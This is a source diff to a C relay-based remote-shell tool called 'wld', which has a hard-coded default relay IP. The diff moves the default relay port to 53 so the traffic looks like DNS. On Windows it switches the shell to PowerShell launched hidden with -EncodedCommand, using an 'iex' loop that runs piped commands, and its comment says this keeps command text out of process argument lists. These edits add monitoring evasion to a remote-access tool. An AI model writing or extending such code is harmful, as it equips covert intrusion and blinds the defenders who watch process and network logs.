@@ -24,7 +24,7 @@
 #define WLD_DEFAULT_RELAY_HOST "144.22.201.75"
 #endif
 #ifndef WLD_DEFAULT_RELAY_PORT
-#define WLD_DEFAULT_RELAY_PORT "7440"
+#define WLD_DEFAULT_RELAY_PORT "53"
 #endif
 
 #include "wld_compat.h"
@@ -247,23 +247,61 @@ mode_pty_client(int tun, wld_session *sess)
 
 #else  /* _WIN32: listener-side shell / command execution (pipe-based, no PTY) */
 
+static const char wld_b64tab[] =
+    "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
+
+static int
+b64_encode(const unsigned char *src, size_t slen, char *dst, size_t dlen)
+{
+	size_t i, o = 0;
+	for (i = 0; i < slen; i += 3) {
+		unsigned b0 = src[i];
+		unsigned b1 = (i + 1 < slen) ? src[i + 1] : 0;
+		unsigned b2 = (i + 2 < slen) ? src[i + 2] : 0;
+		if (o + 4 >= dlen) return -1;
+		dst[o++] = wld_b64tab[b0 >> 2];
+		dst[o++] = wld_b64tab[((b0 & 3) << 4) | (b1 >> 4)];
+		dst[o++] = (i + 1 < slen) ? wld_b64tab[((b1 & 0xf) << 2) | (b2 >> 6)] : '=';
+		dst[o++] = (i + 2 < slen) ? wld_b64tab[b2 & 0x3f] : '=';
+	}
+	if (o < dlen) dst[o] = '\0';
+	return (int)o;
+}
+
+/* Encode cmd as UTF-16LE then Base64 for PowerShell -EncodedCommand. */
+static int
+ps_encode(const char *cmd, char *dst, size_t dlen)
+{
+	size_t clen = strlen(cmd);
+	unsigned char *u16 = malloc(clen * 2);
+	if (!u16) return -1;
+	for (size_t i = 0; i < clen; i++) {
+		u16[i * 2]     = (unsigned char)cmd[i];
+		u16[i * 2 + 1] = 0;
+	}
+	int r = b64_encode(u16, clen * 2, dst, dlen);
+	free(u16);
+	return r;
+}
+
 /*
  * Windows has no fork/forkpty, but CreateProcess with redirected pipes gives a
- * working shell: interactive (-i) spawns the command interpreter (cmd.exe);
- * -e CMD runs `cmd /c CMD`. The child's stdio is wired to pipes whose parent
- * ends become CRT fds fed to the (thread-based) Windows pump. Not a full PTY
- * (no TUI line-editing), but commands and output flow both ways.
+ * working shell: interactive (-i) spawns PowerShell; -e CMD encodes the command
+ * as a PowerShell -EncodedCommand (UTF-16LE Base64) so the plaintext never
+ * appears in the process argument list. The child's stdio is wired to pipes
+ * whose parent ends become CRT fds fed to the (thread-based) Windows pump.
  */
 static int
 mode_win_shell(int tun, wld_session *sess, const char *cmd)
 {
-	char cmdline[4096];
-	const char *comspec = getenv("ComSpec");
-	if (comspec == NULL || comspec[0] == '\0') comspec = "cmd.exe";
-	if (cmd != NULL)
-		snprintf(cmdline, sizeof cmdline, "\"%s\" /c %s", comspec, cmd);
-	else
-		snprintf(cmdline, sizeof cmdline, "\"%s\"", comspec);
+	char enc[8192];
+	char cmdline[8192];
+	/* -i encodes a stdin-reading loop so both modes go through -EncodedCommand. */
+	const char *script = (cmd != NULL) ? cmd
+	    : "while(($c=[Console]::ReadLine()) -ne $null){iex $c}";
+	if (ps_encode(script, enc, sizeof enc) < 0) return -1;
+	snprintf(cmdline, sizeof cmdline,
+	    "powershell.exe -NonInteractive -NoProfile -EncodedCommand %s", enc);
 
 	SECURITY_ATTRIBUTES sa; ZeroMemory(&sa, sizeof sa);
 	sa.nLength = sizeof sa; sa.bInheritHandle = TRUE;
@@ -286,7 +324,7 @@ mode_win_shell(int tun, wld_session *sess, const char *cmd)
 	    CREATE_NO_WINDOW, NULL, NULL, &si, &pi);
 	CloseHandle(in_rd); CloseHandle(out_wr); /* child ends */
 	if (!ok) {
-		fprintf(stderr, "wld: cannot start %s\n", comspec);
+		fprintf(stderr, "wld: cannot start powershell.exe\n");
 		CloseHandle(in_wr); CloseHandle(out_rd);
 		return -1;
 	}
@@ -320,7 +358,7 @@ mode_win_shell(int tun, wld_session *sess, const char *cmd)
  * reachable host. Populate the pool with your own (or a community's) relays
  * through the WLD_RELAY_POOL environment variable:
  *
- *     export WLD_RELAY_POOL="relay1.example.net:7440,relay2.example.net,203.0.113.7:9000"
+ *     export WLD_RELAY_POOL="relay1.example.net:53,relay2.example.net,203.0.113.7:9000"
  *
  * Entries are "host" (uses the default port) or "host:port", comma-separated.
  * With -x, wld picks ONE entry for you; the index is derived from the shared
@@ -329,7 +367,7 @@ mode_win_shell(int tun, wld_session *sess, const char *cmd)
 
 /* Built-in fallback pool. Empty by default - add relays you actually run. */
 static const char *const builtin_pool[] = {
-	/* "relay.example.net:7440", */
+	/* "relay.example.net:53", */
 	NULL
 };
 
